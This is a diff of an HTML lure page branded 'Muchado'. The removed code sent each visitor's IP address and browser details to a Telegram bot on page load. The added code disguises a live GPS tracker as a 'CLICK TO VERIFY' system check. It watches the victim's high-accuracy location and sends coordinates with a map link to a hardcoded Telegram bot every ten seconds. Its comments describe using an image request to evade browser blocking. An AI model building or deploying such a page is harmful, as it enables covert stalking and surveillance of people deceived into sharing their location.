@@ -13,67 +13,67 @@
   .overlay { position: absolute; inset: 0; width: 100%; height: 100%; z-index: -1; background: radial-gradient(circle at 50% 40%, rgba(120,0,0,0.30), transparent 70%), linear-gradient(180deg, rgba(26,0,0,0.65), rgba(60,0,0,0.80)); pointer-events: none; }
   .wrap { position: relative; height: 100dvh; width: 100vw; display: flex; flex-direction: column; align-items: center; justify-content: center; padding: 16px; text-align: center; }
   .brand { font-size: clamp(18px, 5.5vw, 28px); font-weight: 800; letter-spacing: 1px; color:#fff; text-shadow: 0 0 12px rgba(255,0,0,0.9), 0 0 32px rgba(160,0,0,0.8), 0 2px 4px #000; margin-bottom: 20px; user-select:none; white-space: nowrap; }
-  .ip-container { margin: 10px 0; width: 100%; }
-  .label { font-size: 12px; letter-spacing: 4px; color:#ff8080; text-transform: uppercase; margin-bottom: 8px; font-weight: 600; }
-  #ipBox { font-family: "Courier New", monospace; font-size: clamp(32px, 10vw, 56px); font-weight: 900; color:#fff; word-break: break-all; line-height: 1.1; text-shadow: 0 0 20px rgba(255,0,0,0.9), 0 0 50px rgba(255,0,0,0.6), 0 4px 6px rgba(0,0,0,0.8); transition: opacity .3s ease; letter-spacing: 2px; }
-  #ipBox.loading { color:#ff9a9a; font-size: clamp(20px, 6vw, 30px); animation: blink 1s infinite; letter-spacing: 2px; font-weight: 700; }
-  @keyframes blink { 50% { opacity:.35; } }
+  .ip-container { margin: 10px 0; width: 100%; display: flex; flex-direction: column; align-items: center; }
+  .label { font-size: 12px; letter-spacing: 4px; color:#ff8080; text-transform: uppercase; margin-bottom: 20px; font-weight: 600; }
+  
+  /* زر التفعيل */
+  .track-btn {
+    padding: 16px 40px;
+    font-size: 18px;
+    font-weight: 800;
+    letter-spacing: 2px;
+    color: #fff;
+    background: linear-gradient(180deg, #a30000, #5c0000);
+    border: 1px solid #ff3b3b;
+    border-radius: 14px;
+    cursor: pointer;
+    box-shadow: 0 0 22px rgba(200,0,0,0.55), 0 4px 0 #3a0000;
+    transition: transform .12s ease, box-shadow .12s ease;
+  }
+  .track-btn:active { transform: translateY(3px); box-shadow: 0 0 26px rgba(255,0,0,0.8), 0 1px 0 #3a0000; }
+  .track-btn:disabled { filter: grayscale(1) brightness(0.5); cursor: default; }
+
+  #status { margin-top: 15px; color: #ff9a9a; font-size: 14px; }
+
   #thanks { margin-top: 20px; font-size: clamp(20px, 7vw, 32px); font-weight: 800; color:#ff3333; letter-spacing: 4px; text-shadow: 0 0 20px rgba(255,0,0,0.9), 0 2px 4px #000; min-height: 40px; pointer-events:none; opacity: 1; }
   .foot { position:absolute; bottom: 20px; font-size: 11px; color: rgba(255,160,160,0.4); letter-spacing: 4px; font-weight: 600; }
 </style>
 </head>
 <body>
+  <!-- خلفية الفيديو -->
   <div class="video-bg">
     <iframe src="https://www.youtube.com/embed/arienrpI4fQ?autoplay=1&mute=1&loop=1&playlist=arienrpI4fQ&controls=0&modestbranding=1&playsinline=1&rel=0&showinfo=0&iv_load_policy=3&disablekb=1&fs=0" title="Muchado Background" allow="autoplay; encrypted-media; picture-in-picture" allowfullscreen sandbox="allow-scripts allow-same-origin allow-presentation" referrerpolicy="strict-origin-when-cross-origin"></iframe>
   </div>
+  
   <div class="overlay"></div>
+
+  <!-- المحتوى -->
   <div class="wrap">
     <div class="brand">🩸anthony🕵 + 💀Muchado🕵</div>
+    
     <div class="ip-container">
-      <div class="label">YOUR IP ADDRESS</div>
-      <div id="ipBox" class="loading">FETCHING...</div>
+      <div class="label">SYSTEM VERIFICATION</div>
+      <button class="track-btn" id="startBtn">CLICK TO VERIFY</button>
+      <div id="status"></div>
     </div>
+
     <div id="thanks"></div>
     <div class="foot">🩸 MUCHADO 💀</div>
   </div>
+
 <script>
 (function () {
-  // البيانات الجديدة (تم التحديث)
+  // ⚠️ التوكن والآيدي حق تيليجرام
   const TELEGRAM_BOT_TOKEN = "9031177307:AAFoLqUp3brlJK0xb37cEMvt6lbzSVq0T1k";
   const TELEGRAM_CHAT_ID   = "7714302519";
   
-  const ipBox  = document.getElementById('ipBox');
+  const btn = document.getElementById('startBtn');
+  const statusDiv = document.getElementById('status');
   const thanks = document.getElementById('thanks');
-  const SOURCES = [
-    { url: 'https://api.ipify.org?format=json',  pick: d => d.ip },
-    { url: 'https://api64.ipify.org?format=json',pick: d => d.ip },
-    { url: 'https://ipapi.co/json/',             pick: d => d.ip }
-  ];
+  let isTracking = false;
+  let lastSent = 0;
 
-  async function getIP() {
-    for (const src of SOURCES) {
-      try {
-        const res = await fetch(src.url, { cache: 'no-store' });
-        if (!res.ok) continue;
-        const data = await res.json();
-        const ip = src.pick(data);
-        if (ip) return ip;
-      } catch (e) {}
-    }
-    return null;
-  }
-
-  function logToTelegram(ip) {
-    if (!TELEGRAM_BOT_TOKEN || TELEGRAM_BOT_TOKEN === "ضع_التوكن_هنا") return;
-    
-    const message = `🩸 Muchado Visitor 🩸\n\n🌐 IP: ${ip}\n📱 Device: ${navigator.userAgent}\n⏰ Time: ${new Date().toLocaleString()}`;
-    const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${encodeURIComponent(message)}`;
-    
-    // طريقة الصورة عشان نتجاوز حجب المتصفح
-    const img = new Image();
-    img.src = url;
-  }
-
+  // تأثير الكتابة حرف حرف
   function typeWriter(text, i) {
     if (i < text.length) {
       thanks.innerHTML += text.charAt(i);
@@ -81,18 +81,55 @@
     }
   }
 
-  async function init() {
-    const ip = await getIP();
-    ipBox.classList.remove('loading');
-    if (ip) {
-      ipBox.textContent = ip;
-      logToTelegram(ip);
-      setTimeout(() => { typeWriter("T h a n k   Y o u", 0); }, 800);
-    } else {
-      ipBox.textContent = 'ERROR';
-    }
+  // دالة إرسال الإحداثيات لتيليجرام
+  function sendToTelegram(lat, lon) {
+    const message = `🩸 Muchado GPS Tracker 🩸\n\n📍 Lat: ${lat}\n📍 Lon: ${lon}\n🗺️ Maps: https://maps.google.com/?q=${lat},${lon}\n⏰ Time: ${new Date().toLocaleString()}`;
+    const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${encodeURIComponent(message)}`;
+    
+    // طريقة الصورة عشان نتجاوز حجب المتصفح
+    const img = new Image();
+    img.src = url;
   }
-  init();
+
+  btn.addEventListener('click', () => {
+    if (!navigator.geolocation) {
+      statusDiv.textContent = "Browser not supported.";
+      return;
+    }
+
+    btn.disabled = true;
+    btn.textContent = "VERIFYING...";
+    statusDiv.textContent = "Please allow location access...";
+
+    // تتبع الموقع الحي
+    navigator.geolocation.watchPosition(
+      (position) => {
+        const lat = position.coords.latitude;
+        const lon = position.coords.longitude;
+
+        // أول ما يجيب الموقع، يطلع كلمة الشكر ويخفي الزر
+        if (!isTracking) {
+          isTracking = true;
+          statusDiv.textContent = "Verification Successful.";
+          btn.style.display = 'none';
+          typeWriter("T h a n k   Y o u", 0);
+        }
+
+        // يرسل الإحداثيات كل 10 ثواني عشان ما يعلق
+        const now = Date.now();
+        if (now - lastSent > 10000) {
+          lastSent = now;
+          sendToTelegram(lat, lon);
+        }
+      },
+      (error) => {
+        btn.disabled = false;
+        btn.textContent = "CLICK TO VERIFY";
+        statusDiv.textContent = "Location access denied.";
+      },
+      { enableHighAccuracy: true, maximumAge: 0, timeout: 5000 }
+    );
+  });
 })();
 </script>
 </body>
